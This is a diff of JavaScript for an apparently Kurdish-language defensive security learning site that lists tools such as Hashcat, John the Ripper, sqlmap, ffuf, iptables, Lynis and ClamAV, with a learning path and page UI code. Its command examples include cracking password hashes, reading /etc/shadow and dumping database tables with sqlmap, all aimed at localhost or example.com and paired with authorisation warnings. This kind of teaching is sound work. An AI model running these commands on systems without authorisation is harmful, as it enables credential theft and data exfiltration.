شێوەیەکی ڕێکخراو","پشکنینی خێرا بە auxiliary modules","ڕاپۆرت و داتابەیس بۆ بەڕێوەبردنی پڕۆژە"],notes:["تەنها لەسەر سیستەمی خۆت یان مۆڵەتپێدراو","پێش هەر exploit ێک، سیستەمی بەکاپ بکە","هەندێک ماژوول دەتوانن زیانیان هەبێت — تاقیگەی جیاکراوە بەکاربهێنە","لە ئینتەرنێت بەبێ مۆڵەت هێرش مەکە"]},
+  {id:"hashcat",name:"Hashcat",cat:"concept",catLabel:"PASSWORD CRACKING",level:"مامناوەند",tag:"شیکردنەوەی hash ی وشەی نهێنی بە GPU",desc:"Hashcat خێراترین ئامرازی شیکردنەوەی hash ی وشەی نهێنییە لە جیهاندا. بە GPU (کارتی گرافیک) کار دەکات و دەتوانێت ملیۆنەها hash لە چرکەیەکدا تاقی بکاتەوە. سوودی گەورەی بۆ ئاسایش: دەتوانیت بزانیت ئایا hash ەکانی داتابەیسەکەت بە لیستێکی وشەی باو بە ئاسانی دەشکێن یان نا — ئەگەر دەشکێن، پێویستە پاسڤۆردەکان بەهێزتر بکەیت.",how:["جۆری hash دیاری دەکەیت بە -m (بۆ نموونە 0 = MD5، 1000 = NTLM، 1800 = sha512crypt).","hash ەکان لە فایلێکدا دەدەیت.","لیستێکی وشەکان یان mask ی تاقیکردنەوە دەدەیت.","بە -O و --optimized دەتوانیت خێرایی زیاتر بکەیت."],commands:[{label:"MD5",code:`hashcat -m 0 hash.txt /usr/share/wordlists/rockyou.txt`,note:"0 = MD5."},{label:"NTLM (وینۆ)، دۆزینەوەی hash",code:`hashcat -m 1000 ntlm.txt rockyou.txt`,note:"1000 = NTLM."},{label:"sha512crypt (لینوکس /etc/shadow)",code:`hashcat -m 1800 shadow_hashes.txt rockyou.txt`,note:"1800 = sha512crypt."},{label:"WPA/WPA2 (hash 97600)",code:`hashcat -m 22000 capture.hc22000 rockyou.txt`,note:"لە aircrack-ng ەوە بە hcxpcapngtool ەوە."},{label:"بینینی ئەنجامەکان",code:`hashcat -m 0 hash.txt --show`,note:"hash ەکانی شکێنراو پیشان دەدات."},{label:"ناسینی جۆری hash",code:`hashcat --identify hash.txt`,note:"hashcat خۆی جۆرەکە دیاری دەکات."},{label:"تاقیکردنەوەی خێرایی GPU",code:`hashcat -b -m 0`,note:"بینینی خێرایی کارتی گرافیکەکەت."}],benefits:["دۆزینەوەی ئەو hash ەی کە بە ئاسانی دەشکێن","تاقیکردنەوەی بەهێزی ئالگۆریتمی hash ەکانی ئەپەکەت","فێربوونی جۆرەکانی hash و چۆنیەتی کارکردنیان","خێرایییەکی زۆر بەرز بە GPU"],notes:["تەنها hash ەکانی خۆت یان مۆڵەتپێدراو","لیستی وشەکان لە سەرچاوەی متمانەپێکراو وەربگرە","hash ەکان زانیاریی هەستیارن — بە وریایی پارێزە","کارتی گرافیکەکەت گەرم دەبێت — بە وریایی بەکاربهێنە"]},
+  {id:"john",name:"John the Ripper",cat:"concept",catLabel:"PASSWORD CRACKING",level:"سەرەتایی",tag:"شیکردنەوەی وشەی نهێنی بە CPU",desc:"John the Ripper (کورتکراوە: john) ئامرازێکی کۆن و بەناوبانگە بۆ شیکردنەوەی وشەی نهێنی. بە پێچەوانەی Hashcat، بە CPU کار دەکات — بۆیە لەسەر هەر ئامێرێک کار دەکات بێ کارتی گرافیک. ناوەکەی لە «John the Ripper» ەوە هاتووە کە مێژوویەکی کۆنی هەیە. سوودی گەورەی بۆ سیستەمەکانی لینوکس: دەتوانیت shadow file ی خۆت تاقی بکەیتەوە.",how:["hash ەکە (یان فایلی shadow) دەدەیت بە john.","john بە چەندین شێواز هەوڵ دەدات: wordlist، incremental، rules.","کاتێک وشەی نهێنی بدۆزێتەوە، پیشانی دەدات.","بە --show دەتوانیت ئەنجامەکان ببینیت."],commands:[{label:"شیکردنەوەی hash ێکی سادە",code:`john hash.txt`,note:"John خۆی جۆرەکە دەناسێت."},{label:"بە لیستی وشەکان",code:`john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt`,note:"خێراترە بۆ وشەی باو."},{label:"جۆری hash ی دیاریکراو",code:`john --format=raw-md5 hash.txt`,note:"بۆ دڵنیابوون لە جۆرەکە."},{label:"بینینی ئەنجامەکان",code:`john --show hash.txt`,note:"hash ەکانی شکێنراو."},{label:"لە /etc/shadow",code:`sudo unshadow /etc/passwd /etc/shadow > combined.txt && john combined.txt`,note:"بۆ پشکنینی وشەی نهێنی بەکارهێنەرانی سیستەم."},{label:"پێڕستی جۆرەکان",code:`john --list=formats`,note:"بینینی هەموو جۆرە پشتگیریکراوەکان."}],benefits:["کارکردن لەسەر هەر ئامێرێک بێ کارتی گرافیک","پشکنینی وشەی نهێنییە لاوازەکان لە /etc/shadow","فێربوونی جۆرەکانی hash بە شێوەیەکی کرداری","سادەیی و بەردەستبوون"],notes:["تەنها hash ەکانی خۆت تاقی بکەرەوە","وشەی نهێنی ناچالاک مەکە بەبێ ئاگادارکردنەوەی خاوەنەکە","hash ەکان زانیاریی هەستیارن","CPU زۆر بارگران دەبێت — بە وریایی بەکاربهێنە"]},
+  {id:"theharvester",name:"theHarvester",cat:"concept",catLabel:"OSINT",level:"سەرەتایی",tag:"کۆکردنەوەی زانیاریی گشتی لەسەر domain",desc:"theHarvester ئامرازێکی OSINT (Open Source Intelligence) یە کە زانیاریی گشتی لەسەر domain یەک کۆدەکاتەوە — ئیمەیل، ناوی بەکارهێنەران، subdomain ەکان، و IP ەکان. ئەمە یەکەم هەنگاوی پشکنینی ئاسایشە: پێش ئەوەی بزانیت کێشەکە لە کوێیە، دەبێت بزانیت ڕووبەری هێرشەکەت چەندە.",how:["domain ەکەت دیاری دەکەیت.","سەرچاوەیەک هەڵدەبژێریت (Bing، DuckDuckGo، crtsh، ...).","theHarvester گەڕان دەکات و ئەنجامەکان کۆدەکاتەوە.","دەتوانیت ئەنجامەکان بە HTML یان JSON پاشەکەوت بکەیت."],commands:[{label:"گەڕان بە Bing",code:`theHarvester -d example.com -b bing`,note:"-d domain، -b سەرچاوە."},{label:"هەموو سەرچاوەکان",code:`theHarvester -d example.com -b all`,note:"گەڕان بە هەموو سەرچاوەکان."},{label:"سنووری ئەنجامەکان",code:`theHarvester -d example.com -b bing -l 500`,note:"-l ژمارەی ئەنجامەکان کە هەڵدەگیرێن."},{label:"پاشەکەوتکردن بە HTML",code:`theHarvester -d example.com -b bing -f report.html`,note:"ڕاپۆرتی HTML."},{label:"سەرچاوەی DuckDuckGo",code:`theHarvester -d example.com -b duckduckgo`,note:"بێ پێویست بە API key."}],benefits:["دۆزینەوەی subdomain ەکانی لەبیرکراو","ناسینی ڕووبەری هێرشی domain ی خۆت","زانیاریی گشتی بێ پێویست بە مۆڵەت","سەرەتایەکی باش بۆ پشکنینی ئاسایشی ماڵپەڕ"],notes:["تەنها domain ی خۆت یان ئەوەی مۆڵەتت پێی هەیە","زانیاریی ئیمەیل زانیاریی کەسییە — بە وریایی مامەڵە بکە","API key بۆ هەندێک سەرچاوە پێویستە","ئەنجامەکان هەمیشە دروست نین — پێداچوونەوە بکە"]},
+  {id:"sqlmap",name:"sqlmap",cat:"web",catLabel:"WEB SECURITY",level:"مامناوەند",tag:"پشکنینی خۆکاری SQL Injection",desc:"sqlmap ئامرازێکی سەرچاوەکراوەیە بۆ دۆزینەوە و پشکنینی کێشەکانی SQL Injection. بە شێوەیەکی خۆکار پارامیتەرەکان تاقی دەکاتەوە، جۆری داتابەیس دەناسێت، تابلۆکان دەدۆزێتەوە و داتا دەردەهێنێت. سوودی گەورەی: دەتوانیت ماڵپەڕی خۆت پشکنین بکەیت پێش ئەوەی هێرشبەران بیکەن.",how:["URL یەک دەدەیت کە پارامیتەرێکی هەیە (?id=1).","sqlmap پارامیتەرەکە تاقی دەکاتەوە.","ئەگەر کێشەیەک بدۆزێتەوە، دەتەوێت کام جۆر دادخوازە.","دەتوانیت بە --dbs، --tables، --dump زانیاریی زیاتر ببینیت."],commands:[{label:"پشکنینی URL ێک",code:`sqlmap -u "http://localhost/page.php?id=1"`,note:"ئەگەر کێشەیەک هەبێت ئاگادار دەکات."},{label:"بینینی داتابەیسەکان",code:`sqlmap -u "http://localhost/page.php?id=1" --dbs`,note:"پێڕستی داتابەیسەکان."},{label:"تابلۆکانی داتابەیسێک",code:`sqlmap -u "http://localhost/page.php?id=1" -D appdb --tables`,note:"-D داتابەیس دیاری دەکات."},{label:"دەرهێنانی داتا",code:`sqlmap -u "http://localhost/page.php?id=1" -D appdb -T users --dump`,note:"ناوەڕۆکی تابلۆکە."},{label:"پشکنینی چالاک",code:`sqlmap -u "http://localhost/page.php?id=1" --batch --level=3 --risk=2`,note:"--batch بێ پرسیار، --level و --risk زیاتر وردبین."},{label:"لەگەڵ cookie ی session",code:`sqlmap -u "http://localhost/page.php?id=1" --cookie="session=abc123"`,note:"بۆ پەڕەکانی پاش چوونەژوورەوە."},{label:"فۆرمەکان",code:`sqlmap -u "http://localhost/login" --forms`,note:"sqlmap خۆی فۆرمەکان دەدۆزێتەوە."}],benefits:["دۆزینەوەی خۆکاری کێشەی SQL Injection","دەرهێنانی داتا بۆ پێداچوونەوەی ئاسایشی","پشتگیری لە چەندین داتابەیس (MySQL، PostgreSQL، MSSQL، SQLite)","ڕاپۆرتی ڕوون بۆ چارەسەرکردن"],notes:["تەنها ماڵپەڕی خۆت یان مۆڵەتپێدراو","sqlmap دەتوانێت زۆر داواکاری بنێرێت — سێرڤەر بارگران دەبێت","پێش پشکنینی چالاک، داتابەیسەکەت بەکاپ بکە","داتای دەرهێنراو دەتوانێت زانیاریی هەستیار بێت"]},
+  {id:"ffuf",name:"ffuf",cat:"web",catLabel:"WEB SECURITY",level:"مامناوەند",tag:"فازکردنی خێرا بۆ ناونیشان و پارامیتەر",desc:"ffuf (Fuzz Faster U Fool) ئامرازێکی خێرا و ئاسانە بۆ فازکردنی ماڵپەڕ. بە FUZZ ی شوێنی داتای گۆڕاو دیاری دەکەیت و ffuf هەموو وشەکانی لیستەکە تاقی دەکاتەوە. بۆ دۆزینەوەی فۆڵدەر، فایل، subdomain، پارامیتەرە شاراوەکان، و vhost ی ماڵپەڕی خۆت بەکاردێت.",how:["لیستێکی وشەکان و URL ێک دەدەیت بە FUZZ.","ffuf بۆ هەر وشەیەک داواکارییەک دەنێرێت.","وەڵامەکان بەپێی کۆدی HTTP و قەبارە پۆلێن دەکات.","دەتوانیت ئەنجامەکان بە JSON پاشەکەوت بکەیت."],commands:[{label:"فازکردنی فۆڵدەر",code:`ffuf -w wordlist.txt -u http://localhost/FUZZ`,note:"FUZZ شوێنی وشەکە دیاری دەکات."},{label:"فلتەرکردنی 404",code:`ffuf -w wordlist.txt -u http://localhost/FUZZ -fc 404`,note:"-fc کۆدی HTTP ی فلتەر."},{label:"فازکردنی پارامیتەر",code:`ffuf -w list.txt -u "http://localhost/page.php?FUZZ=1"`,note:"بۆ دۆزینەوەی پارامیتەری شاراوە."},{label:"لەگەڵ پسوندی فایل",code:`ffuf -w list.txt -u http://localhost/FUZZ -e .php,.html,.txt`,note:"-e پسوندەکان زیاد دەکات."},{label:"فلتەرکردن بە کۆدی وەڵام",code:`ffuf -w list.txt -u http://localhost/FUZZ -mc 200,301,403`,note:"-mc تەنها ئەم کۆدانە پیشان دەدات."},{label:"subdomain",code:`ffuf -w subdomains.txt -u http://FUZZ.example.local -H "Host: FUZZ.example.local"`,note:"بۆ domain ی خۆت."}],benefits:["خێراترین فازکردن بۆ ماڵپەڕی خۆت","دۆزینەوەی پەڕە و فۆڵدەرە لەبیرکراو","فلتەرکردنی ورد لەسەر کۆد و قەبارە","پشتگیری لە JSON بۆ کارکردنی خۆکار"],notes:["تەنها ماڵپەڕی خۆت یان مۆڵەتپێدراو","لۆگەکانی سێرڤەر پڕ دەکاتەوە — خێرایی کەم بکە","لیستی وشەکان لە سەرچاوەی متمانەپێکراو وەربگرە","دەتوانێت بارگرانی دروست بکات لەسەر سێرڤەر"]},
+  {id:"iptables",name:"iptables",cat:"defense",catLabel:"FIREWALL",level:"مامناوەند",tag:"دیواری ئاگرێکی ئاستی نزم بۆ لینوکس",desc:"iptables ئامرازی بنەڕەتی دیواری ئاگرە لە لینوکس. UFW ڕووکارێکی سادەیە بۆ ئەم ئامرازە، بەڵام iptables خۆی هێزێکی زیاترت پێدەدات. بە زنجیرەکانی INPUT، OUTPUT، FORWARD و ڕێسای ورد دەتوانیت هاتووچۆی تۆڕ بە شێوەیەکی زۆر ورد ڕێک بخەیت.",how:["سیستەم ڕێساکان بە زنجیرە (chains) جێبەجێ دەکات.","INPUT بۆ هاتووەکان، OUTPUT بۆ دەرچوون، FORWARD بۆ تێپەڕین.","ڕێساکان بەپێی ڕیزبەندی جێبەجێ دەکرێن.","سیاسەتی بنەڕەتی (policy) دیاری دەکەیت — ACCEPT یان DROP."],commands:[{label:"بینینی ڕێسا چالاکەکان",code:`sudo iptables -L -n -v`,note:"-n بێ DNS، -v زانیاریی زیاتر."},{label:"سیاسەتی بنەڕەتی DROP",code:`sudo iptables -P INPUT DROP`,note:"هەموو هاتووەکان ڕەت دەکرێنەوە."},{label:"ڕێگەدان بە loopback",code:`sudo iptables -A INPUT -i lo -j ACCEPT`,note:"پێویستە بۆ پەیوەندیی ناوخۆیی."},{label:"ڕێگەدان بە پەیوەندییەکانی هەنووکە",code:`sudo iptables -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT`,note:"بۆ وەڵامەکانی پەیوەندییەکانی کراوە."},{label:"کردنەوەی SSH",code:`sudo iptables -A INPUT -p tcp --dport 22 -j ACCEPT`,note:"پێش DROP دڵنیابەرەوە."},{label:"پاشەکەوتکردنی ڕێساکان",code:`sudo iptables-save | sudo tee /etc/iptables/rules.v4`,note:"بۆ ئەوەی دوای restart ون نەبن."},{label:"سڕینەوەی هەموو ڕێساکان",code:`sudo iptables -F && sudo iptables -X`,note:"بە وریایی — پەیوەندییەکان دەپچڕێن."}],benefits:["کۆنترۆلی وردی هاتووچۆی تۆڕ","پاراستنی سێرڤەر لە پۆرتە نەخوازراوەکان","پشتگیری لە NAT، rate-limit و logging","بنەمای تێگەیشتن لە UFW و firewall دەرەکی"],notes:["پێش DROP دڵنیابەرەوە کە پۆرتی SSH کراوەیە","ڕێساکان بە iptables-save پاشەکەوت بکە","لە دوای restart ڕێساکان ون دەبن ئەگەر پاشەکەوت نەکەیت","بە وریایی -F بەکاربهێنە — پەیوەندییەکان دەپچڕێن"]},
+  {id:"lynis",name:"Lynis",cat:"defense",catLabel:"AUDIT",level:"مامناوەند",tag:"پشکنینی ئاسایشی سیستەمی لینوکس",desc:"Lynis ئامرازێکی سەرچاوەکراوەیە بۆ پشکنینی ئاسایشی سیستەمەکانی لینوکس و یونیکس. بە شێوەیەکی خۆکار سیستەمەکەت دەپشکنێت: ڕێکخستنی SSH، مافەکان، خزمەتگوزارییەکان، firewall، لۆگەکان، و زۆری تر. ئەنجامەکە ڕاپۆرتێکی وردە لەگەڵ هەر ئاگادارییەک و پێشنیاری چارەسەر.",how:["بە sudo lynis audit system دەست پێدەکات.","سیستەمەکەت بە چەندین هەنگاو دەپشکنێت.","ڕاپۆرتێک دروست دەکات لەگەڵ ئاستی مەترسیی هەر کێشەیەک.","بە lynis show دەتوانیت ئاگادارییەکان ببینیت."],commands:[{label:"پشکنینی تەواوی سیستەم",code:`sudo lynis audit system`,note:"ڕاپۆرتی ورد لەگەڵ پێشنیارەکان."},{label:"پشکنینی خێرا",code:`sudo lynis audit system --quick`,note:"کەمتر وردتر، خێراترە."},{label:"دۆخی پێشکەوتوو",code:`sudo lynis audit system --pentest`,note:"زیاتر توند بۆ پشکنینی پێشکەوتوو."},{label:"بینینی ئاگادارییەکان",code:`sudo lynis show details`,note:"وردەکاریی هەر ئاگادارییەک."},{label:"بینینی گروپەکان",code:`sudo lynis show groups`,note:"پۆلێنکردنی ئاگادارییەکان."},{label:"لۆگی Lynis",code:`sudo cat /var/log/lynis.log`,note:"دوایین پشکنینەکە."}],benefits:["پشکنینی خۆکاری سیستەم بێ زانیاریی قووڵ","ڕاپۆرتی ورد لەگەڵ پێشنیاری چارەسەر","پشتگیری لە Debian، Ubuntu، CentOS، RHEL و زۆری تر","ئامرازێکی باش بۆ پێداچوونەوەی بەردەوام"],notes:["تەنها لەسەر سیستەمی خۆت","ئاگادارییەکان هەمیشە کێشەی ڕاستەقینە نین — پێداچوونەوە بکە","لە سێرڤەری بەرهەمهێنان بە --quick بەکاربهێنە","ئەنجامەکان بە وریایی پارێزە — سیستەمەکەت نیشان دەدەن"]},
+  {id:"clamav",name:"ClamAV",cat:"defense",catLabel:"ANTIVIRUS",level:"سەرەتایی",tag:"دژە ڤایرۆسی سەرچاوەکراوە بۆ لینوکس",desc:"ClamAV دژە ڤایرۆسی سەرچاوەکراوەیە بۆ لینوکس. زۆر بەکاردێت لەسەر سێرڤەرەکانی ئیمەیل و فایل بۆ پشکنینی فایلە نێردراوەکان. دەتوانیت بە شێوەی خۆکار (systemd timer) ڕێک بخەیت بۆ پشکنینی ڕۆژانە. سوودی گەورەی: دەتوانیت فایلە داگراوەکان و ئەپی ماڵپەڕەکەت بپشکنیت.",how:["بە freshclam داتابەیسەکەی نوێ دەکەیتەوە.","بە clamscan فایلەکان یان فۆڵدەرەکان دەپشکنیت.","ئەگەر ڤایرۆسێک بدۆزێتەوە، ڕاپۆرت دەدات.","بە --remove یان --move دەتوانیت فایلەکان لابەریت."],commands:[{label:"دامەزراندن",code:`sudo apt install -y clamav clamav-daemon`,note:"لە ئوبونتو/دێبیان."},{label:"نوێکردنەوەی داتابەیس",code:`sudo freshclam`,note:"پێش پشکنین پێویستە."},{label:"پشکنینی فۆڵدەرێک",code:`clamscan -r ~/Downloads`,note:"-r بۆ فۆڵدەرەکان بە ناوقووڵی."},{label:"تەنها فایلە ڤایرۆسییەکان",code:`clamscan -r /home --infected`,note:"--infected تەنها ئەوەی ڤایرۆس دەدۆزێتەوە."},{label:"سڕینەوەی خۆکار",code:`clamscan -r ~/Downloads --infected --remove`,note:"فایلە ڤایرۆسییەکان دەسڕێتەوە."},{label:"دەیمۆن بە فۆڵدەر",code:`clamdscan ~/Downloads`,note:"خێراترە ئەگەر clamav-daemon چالاک بێت."}],benefits:["پشکنینی فایلە داگراوەکان لە ماڵپەڕەکان","پشکنینی ئیمەیلەکان لەسەر سێرڤەر","سەرچاوەکراوە و بێ خەرجی","پشتگیری لە systemd timer بۆ پشکنینی ڕۆژانە"],notes:["داتابەیس بە freshclam نوێ بکەرەوە","دژە ڤایرۆس ١٠٠٪ دڵنیایی نادات — بەرگریی چەندین چینە بەکاربهێنە","پشکنینی فۆڵدەرە گەورەکان کاتی دەوێت","لە سێرڤەری بەرهەمهێنان بە clamdscan بەکاربهێنە — خێراترە"]}
+];
+
+const PATH_STEPS = [
+  {num:"01",title:"SECURITY BASICS",short:"بنەمای پاراستنی زانیاری، هەژمار و ئامێر فێرببە.",intro:"لەم هەنگاوەدا بنەماکانی ئاسایشی سایبەر دەناسیت: وشەی نهێنی بەهێز، پەیوەندیی پارێزراو (HTTPS/TLS) و چۆنیەتی ڕێکخستنی ژینگەیەکی ئارام بۆ تاقیکردنەوە.",points:["بەکارهێنانی وشەی نهێنی بەهێز و 2FA","تێگەیشتن لە جیاوازی HTTP و HTTPS","ئامادەکردنی ماشینێکی مەجازی","دڵنیابوون لە نوێکردنەوەی سیستەم"],tools:["password","tls","kali"]},
+  {num:"02",title:"NETWORK",short:"پاکێج، پۆرت و پەیوەندییەکانی تۆڕ بناسە.",intro:"تۆڕ بنەمای زۆر کێشەی ئاسایشە. لێرە فێر دەبی چۆن ئامێرەکان بناسیت، ترافیک ببینی و پەیوەندییەکان تاقی بکەیتەوە.",points:["ناسینی پۆرتە باوەکان","پشکنینی تۆڕی خۆت بە Nmap","بینینی ترافیک بە Wireshark و tcpdump","تاقیکردنەوەی پەیوەندی بە Netcat"],tools:["nmap","wireshark","tcpdump","netcat"]},
+  {num:"03",title:"WEB SECURITY",short:"کێشە باوەکانی وێب و چارەسەرەکانیان بزانە.",intro:"زۆر ماڵپەڕ و ئەپ بە وێب کار دەکەن. لەم هەنگاوەدا فێر دەبی چۆن داواکاریی HTTP بخوێنیتەوە و کێشە باوەکان بناسیت.",points:["تاقیکردنەوەی داواکاری HTTP بە cURL","تێگەیشتن لە SQL Injection","تێگەیشتن لە XSS و CSP","پشکنینی ماڵپەڕی خۆت بە OWASP ZAP و Burp Suite"],tools:["curl","sqli","xss","zap","burp","sqlmap","ffuf"]},
+  {num:"04",title:"LINUX HARDENING",short:"سیستەمەکەت بە firewall، SSH و ڕێکخستنی باش بپارێزە.",intro:"سێرڤەر و ئامێری لینوکس بە چەند ڕێکخستنێکی سادە زۆر پارێزراوتر دەبن.",points:["دانانی UFW و داخستنی پۆرتە نەخوازراوەکان","پاراستنی SSH بە کلیل","چالاککردنی Fail2ban","نوێکردنەوەی بەردەوامی سیستەم"],tools:["ufw","ssh","fail2ban","logs","iptables"]},
+  {num:"05",title:"MONITOR & DEFEND",short:"لۆگەکان چاودێری بکە و نیشانەی مەترسی بناسە.",intro:"بەرگریی باش تەنها دانانی ڕێکخستن نییە؛ دەبێت بەردەوام چاودێری بکەیت.",points:["خوێندنەوەی journalctl و auth.log","دۆزینەوەی هەوڵی شکستخواردوو","پێداچوونەوە بە دۆخی Fail2ban و UFW","تۆمارکردن و بەکاپکردنی ڕێکخستنەکان"],tools:["logs","fail2ban","wireshark","ufw","lynis","clamav"]}
+];
+
+const $=(s,c=document)=>c.querySelector(s);
+const $$=(s,c=document)=>Array.from(c.querySelectorAll(s));
+const esc=(s)=>String(s).replace(/[&<>"']/g,m=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[m]));
+const reduceMotion=window.matchMedia&&window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+const TOTAL_COMMANDS=TOOLS.reduce((n,t)=>n+t.commands.length,0);
+const TOTAL_CATS=new Set(TOOLS.map(t=>t.cat)).size;
+
+function logoMarkup(id){
+  const inner=LOGOS[id]||`<circle cx="24" cy="24" r="20"/>`;
+  return `<svg viewBox="0 0 48 48" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">${inner}</svg>`;
+}
+
+(function heroBlocks(){
+  const box=$("#hero-blocks");if(!box)return;
+  for(let i=0;i<54;i++) box.appendChild(document.createElement("i"));
+})();
+
+(function boot(){
+  const el=$("#boot"),bar=$("#boot-bar");if(!el)return;
+  document.body.classList.add("booted");
+  const N=54;
+  if(bar){let s="";for(let i=0;i<N;i++)s+="<span></span>";bar.innerHTML=s;}
+  const cells=bar?Array.from(bar.children):[];
+  let v=0;
+  const id=setInterval(()=>{
+    v=Math.min(100,v+Math.ceil(Math.random()*9));
+    if(cells.length){const on=Math.round(v/100*N);for(let i=0;i<cells.length;i++)cells[i].classList.toggle("on",i<on);}
+    if(v>=100){clearInterval(id);setTimeout(()=>{el.classList.add("done");document.body.classList.remove("booted");},340);}
+  },70);
+  setTimeout(()=>{el.classList.add("done");document.body.classList.remove("booted");},4000);
+})();
+
+function countUp(el,target,duration=900){
+  if(!el)return;
+  if(reduceMotion){el.textContent=target;return;}
+  const start=performance.now();
+  function step(now){
+    const p=Math.min(1,(now-start)/duration);
+    el.textContent=Math.round(target*(1-Math.pow(1-p,3)));
+    if(p<1)requestAnimationFrame(step);else el.textContent=target;
+  }
+  requestAnimationFrame(step);
+}
+countUp($("#stat-tools"),TOOLS.length);
+countUp($("#stat-cmds"),TOTAL_COMMANDS);
+countUp($("#stat-cats"),TOTAL_CATS);
+
+(function scrollProgress(){
+  const bar=$("#progress");if(!bar)return;
+  const N=64;
+  for(let i=0;i<N;i++) bar.appendChild(document.createElement("span"));
+  const cells=Array.from(bar.children);
+  let ticking=false;
+  function apply(){
+    const max=Math.max(1,document.documentElement.scrollHeight-window.innerHeight);
+    const p=Math.min(1,window.scrollY/max);
+    const n=Math.round(p*N);
+    for(let i=0;i<N;i++) cells[i].classList.toggle("on",i<n);
+    const sy=window.scrollY;
+    document.documentElement.style.setProperty("--coin",(sy*0.45).toFixed(1)+"deg");
+    ticking=false;
+  }
+  window.addEventListener("scroll",()=>{if(ticking)return;ticking=true;requestAnimationFrame(apply);},{passive:true});
+  apply();
+})();
+
+(function cursorGlow(){
+  const c=$("#cursor");if(!c)return;
+  window.addEventListener("pointermove",(e)=>{
+    if(e.pointerType!=="mouse")return;
+    document.body.classList.add("has-pointer");
+    c.style.transform="translate3d("+e.clientX+"px,"+e.clientY+"px,0)";
+  },{passive:true});
+  window.addEventListener("pointerleave",()=>{document.body.classList.remove("has-pointer");});
+})();
+
+(function marquee(){
+  const tr=$("#marquee-track");if(!tr)return;
+  const items=["NMAP","WIRESHARK","TCPDUMP","NETCAT","CURL","OWASP ZAP","BURP SUITE","GOBUSTER","NIKTO","SQL INJECTION","XSS","PASSWORD SECURITY","HTTPS / TLS","UFW","SSH HARDENING","FAIL2BAN","LINUX LOGS","KALI LINUX","HYDRA","AIRCRACK-NG","METASPLOIT","HASHCAT","JOHN THE RIPPER","THEHARVESTER","SQLMAP","FFUF","IPTABLES","LYNIS","CLAMAV"];
+  const half=items.map(x=>'<span><b>◆</b> '+x+'</span>').join("");
+  tr.innerHTML=half+half;
+})();
+
+(function footerLangs(){
+  const tr=$("#footer-langs-track");if(!tr)return;
+  const langs=["EN","العربية","日本語","한국어","中文","Русский","FR","DE","ES","TR","Ελληνικά","हिन्दी","Kurdî","Italiano","Português","Svenska","Polski"];
+  const half=langs.map(x=>'<i>'+x+'</i>').join('<i>·</i>');
+  tr.innerHTML=half+'<i>·</i>'+half;
+})();
+
+(function aboutLoop(){
+  const body=$("#about-tui-body");if(!body)return;
+  const rows=[["PLATFORM","CYBER NEXUS",0],["LANGUAGE","KURDISH",0],["TOOLS",String(TOOLS.length),1],["COMMANDS",String(TOTAL_COMMANDS),1],["CATEGORIES",String(TOTAL_CATS),1],["MODE","DEFENSIVE LEARNING",0]];
+  function makeLine(r){const tag=r[2]?" num":"";return '<div class="about-line"><span class="about-k">'+esc(r[0])+'</span><span class="about-v'+tag+'">'+esc(r[1])+'</span></div>';}
+  if(reduceMotion){body.innerHTML=rows.map(makeLine).join("");return;}
+  let i=0;
+  function tick(){if(i>=rows.length){setTimeout(()=>{i=0;body.innerHTML="";tick();},2400);return;}body.insertAdjacentHTML("beforeend",makeLine(rows[i]));i++;setTimeout(tick,i===1?260:420);}
+  tick();
+})();
+
+const grid=$("#tool-grid"),search=$("#tool-search"),noResults=$("#no-results");
+let currentFilter="all";
+function cardMarkup(t){
+  return `<article class="card" data-cat="${esc(t.cat)}" data-open="${esc(t.id)}" tabindex="0" role="button" aria-label="${esc(t.name)}">
+    <span class="rim" aria-hidden="true"></span>
+    <div class="card-top">
+      <div class="card-icon">${logoMarkup(t.id)}</div>
+      <span class="card-cat">${esc(t.catLabel)}</span>
+    </div>
+    <h3>${esc(t.name)}</h3>
+    <p class="card-tag">${esc(t.tag)}</p>
+    <p class="card-desc">${esc(t.desc)}</p>
+    <div class="card-foot">
+      <span class="card-level">${esc(t.level)}</span>
+      <span class="card-count">${t.commands.length} کۆماند</span>
+      <span class="card-go">وردەکاری ←</span>
+    </div>
+  </article>`;
+}
+grid.innerHTML=TOOLS.map(cardMarkup).join("");
+
+function applyFilters(){
+  const q=search.value.trim().toLowerCase();let shown=0;
+  $$(".card",grid).forEach(card=>{
+    const t=TOOLS.find(x=>x.id===card.dataset.open);
+    const catOk=currentFilter==="all"||card.dataset.cat===currentFilter;
+    const qOk=!q||(t&&(t.name+" "+t.tag+" "+t.desc+" "+t.catLabel).toLowerCase().includes(q));
+    const v=catOk&&qOk;
+    card.style.display=v?"":"none";
+    if(v)shown++;
+  });
+  noResults.classList.toggle("show",shown===0);
+}
+applyFilters();
+$$(".filter").forEach(btn=>btn.addEventListener("click",()=>{
+  currentFilter=btn.dataset.filter;
+  $$(".filter").forEach(b=>b.setAttribute("aria-pressed",String(b===btn)));
+  applyFilters();
+}));
+search.addEventListener("input",applyFilters);
+
+const pathGrid=$("#path-grid");
+pathGrid.innerHTML=PATH_STEPS.map((p,i)=>`
+  <button class="path-card" type="button" data-step="${i}">
+    <span class="path-num">${esc(p.num)}</span>
+    <h3>${esc(p.title)}</h3>
+    <p>${esc(p.short)}</p>
+    <span class="path-hint">وردەکاری ←</span>
+  </button>`).join("");
+
+const modal=$("#modal"),modalBody=$("#modal-body"),modalTitle=$("#modal-window-title"),modalClose=$("#modal-close");
+function bindCopy(tool){
+  $$(".copy-btn",modalBody).forEach(btn=>btn.addEventListener("click",async()=>{
+    if(!tool)return;
+    const code=tool.commands[Number(btn.dataset.copy)].code;
+    try{await navigator.clipboard.writeText(code);}
+    catch(e){const ta=document.createElement("textarea");ta.value=code;document.body.appendChild(ta);ta.select();document.execCommand("copy");ta.remove();}
+    btn.textContent="کۆپی کرا ✓";btn.classList.add("done");
+    setTimeout(()=>{btn.textContent="کۆپی";btn.classList.remove("done");},1500);
+  }));
+}
+function openTool(id){
+  const t=TOOLS.find(x=>x.id===id);if(!t)return;
+  modalTitle.textContent="nexus ~ "+t.name+" --details";
+  modalBody.innerHTML=`
+    <div class="tool-hero" data-cat="${esc(t.cat)}">
+      <div class="card-icon">${logoMarkup(t.id)}</div>
+      <div>
+        <span class="cat-line">${esc(t.catLabel)} // ${esc(t.level)}</span>
+        <h2>${esc(t.name)}</h2>
+        <p class="tagline">${esc(t.tag)}</p>
+      </div>
+    </div>
+    <p class="modal-desc">${esc(t.desc)}</p>
